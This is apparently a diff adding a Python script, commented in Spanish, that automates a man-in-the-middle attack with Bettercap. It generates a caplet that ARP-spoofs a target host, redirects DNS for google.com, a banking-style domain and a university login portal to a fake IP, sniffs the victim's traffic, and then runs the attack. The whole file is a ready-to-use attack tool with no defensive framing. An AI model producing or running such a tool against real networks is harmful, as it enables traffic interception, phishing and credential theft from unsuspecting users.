@@ -1,0 +1,64 @@
+#!/usr/bin/env python3
+import os
+import sys
+import subprocess
+import time
+
+INTERFACE = "eth0"
+TARGET_IP = "20.25.83.11"
+FAKE_IP = "20.25.83.99"
+DOMAINS = "google.com,mi-banco.com,aula.uapa.edu.do"
+CAPLET_FILE = "dns_attack.cap"
+
+def verificar_privilegios():
+    """Asegura que el script se ejecute con permisos de root"""
+    if os.getuid() != 0:
+        print("[-] Error: Este script requiere privilegios de administrador.")
+        print(f"[*] Intenta ejecutarlo usando: sudo python3 {sys.argv[0]}")
+        sys.exit(1)
+
+def crear_archivo_caplet():
+    """Genera las instrucciones dinámicas para los módulos de Bettercap"""
+    print("[*] Generando archivo caplet de configuración...")
+    contenido_caplet = f"""# Configuración de automatización MitM + DNS Spoofing
+set arp.spoof.targets {TARGET_IP}
+set dns.spoof.domains {DOMAINS}
+set dns.spoof.address {FAKE_IP}
+
+# Inicialización de módulos
+arp.spoof on
+dns.spoof on
+net.sniff on
+"""
+    with open(CAPLET_FILE, "w") as f:
+        f.write(contenido_caplet)
+    print(f"[+] Archivo {CAPLET_FILE} creado correctamente.")
+
+def ejecutar_ataque_bettercap():
+    verificar_privilegios()
+    crear_archivo_caplet()
+    
+    print(f"[*] Iniciando automatización de ataque de DNS Spoofing en la interfaz {INTERFACE}...")
+    
+    # Construcción del comando nativo para invocar Bettercap junto al caplet
+    comando = ["bettercap", "-iface", INTERFACE, "-caplet", CAPLET_FILE]
+    
+    try:
+        print("[+] Activando envenenamiento ARP e inyección de respuestas DNS...")
+        print("[*] El ataque permanecerá activo. Presione CTRL+C en cualquier momento para detenerlo.")
+        
+        # Se ejecuta el proceso manteniendo la salida en consola para monitorear las queries de la víctima
+        subprocess.run(comando, check=True)
+        
+    except FileNotFoundError:
+        print("[-] Error: 'bettercap' no se encuentra instalado en este sistema.")
+        print("[*] Puedes instalarlo ejecutando: sudo apt update && sudo apt install bettercap -y")
+    except KeyboardInterrupt:
+        print("\n[-] Ataque detenido por el usuario. Limpiando entorno...")
+    finally:
+        if os.path.exists(CAPLET_FILE):
+            os.remove(CAPLET_FILE)
+            print("[+] Archivo temporal caplet removido.")
+
+if __name__ == "__main__":
+    ejecutar_ataque_bettercap()
